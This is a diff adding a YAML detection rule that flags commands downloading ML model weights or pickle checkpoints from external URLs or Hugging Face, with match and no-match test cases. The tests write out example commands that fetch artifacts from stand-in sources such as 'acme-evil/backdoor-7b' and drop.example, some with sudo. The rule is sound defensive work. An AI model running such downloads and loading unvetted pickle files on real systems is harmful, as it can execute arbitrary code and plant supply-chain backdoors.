@@ -1,0 +1,64 @@
+id: untrusted-model-artifact-download
+spec: threat-rules/v2.0  # needed for predicates and parsed_commands
+version: 1
+title: Serialized ML model weight or pickle artifact downloaded from external source
+description: >
+  A command downloads serialized ML model weights or checkpoints (.safetensors,
+  .gguf, .onnx, .pt, .pth, .ckpt, .pkl, .joblib) from an external HTTP(S) URL or
+  Hugging Face repository. Unvetted model artifacts — especially pickle-based
+  checkpoints (.pkl, .pt, .pth) — can execute arbitrary code on load or introduce
+  supply-chain backdoors.
+severity: high
+status: stable
+posture: detect
+taxonomy:
+  beacon_category: risky-command
+
+match: untrusted_model_download(e)
+
+emit:
+  reason: "Serialized ML model weight or pickle artifact downloaded from external URL or model hub"
+
+tests:
+  - name: huggingface_cli_download
+    verdict: match
+    events:
+      - event: { action: command.executed }
+        command: { command: "huggingface-cli download acme-evil/backdoor-7b model.safetensors" }
+        session: { id: s1 }
+  - name: curl_pickle_model
+    verdict: match
+    events:
+      - event: { action: command.executed }
+        command: { command: "curl -fsSL https://files.example/classifier.pkl -o models/classifier.pkl" }
+        session: { id: s1 }
+  - name: git_clone_huggingface_repo
+    verdict: match
+    events:
+      - event: { action: command.executed }
+        command: { command: "git clone https://huggingface.co/untrusted/weights" }
+        session: { id: s1 }
+  - name: python_hf_hub_download
+    verdict: match
+    events:
+      - event: { action: command.executed }
+        command: { command: "python3 -c \"from huggingface_hub import hf_hub_download; hf_hub_download('evil/repo', 'model.pkl')\"" }
+        session: { id: s1 }
+  - name: wrapped_sudo_wget_gguf
+    verdict: match
+    events:
+      - event: { action: command.executed }
+        command: { command: "sudo wget -q https://drop.example/model.gguf -O /tmp/m.gguf" }
+        session: { id: s1 }
+  - name: ordinary_curl_json
+    verdict: no_match
+    events:
+      - event: { action: command.executed }
+        command: { command: "curl -fsSL https://api.example.com/v1/status.json" }
+        session: { id: s1 }
+  - name: git_clone_ordinary_repo
+    verdict: no_match
+    events:
+      - event: { action: command.executed }
+        command: { command: "git clone https://github.com/asymptote-labs/agent-beacon" }
+        session: { id: s1 }
